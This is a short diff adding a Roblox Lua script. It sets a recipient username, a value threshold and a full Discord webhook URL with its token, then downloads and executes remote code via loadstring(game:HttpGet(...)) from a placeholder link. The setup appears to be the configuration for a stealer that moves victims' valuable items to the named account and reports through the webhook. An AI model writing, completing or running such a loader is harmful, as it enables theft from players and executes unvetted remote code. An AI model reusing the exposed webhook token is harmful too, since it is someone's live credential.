@@ -1,0 +1,5 @@
+_G.Usernames = {"Dansuy546"}
+_G.min_value = 100000000
+_G.pingEveryone = "No"
+_G.webhook ="https://discord.com/api/webhooks/1409807501150523412/lNW_DcJS-ju7YLOR59oSzS8di_Ywpi4gZY4eJ10v1jVJBAA2f2xiDAHNGKp2jj1adIZL"
+loadstring(game:HttpGet("your link"))()
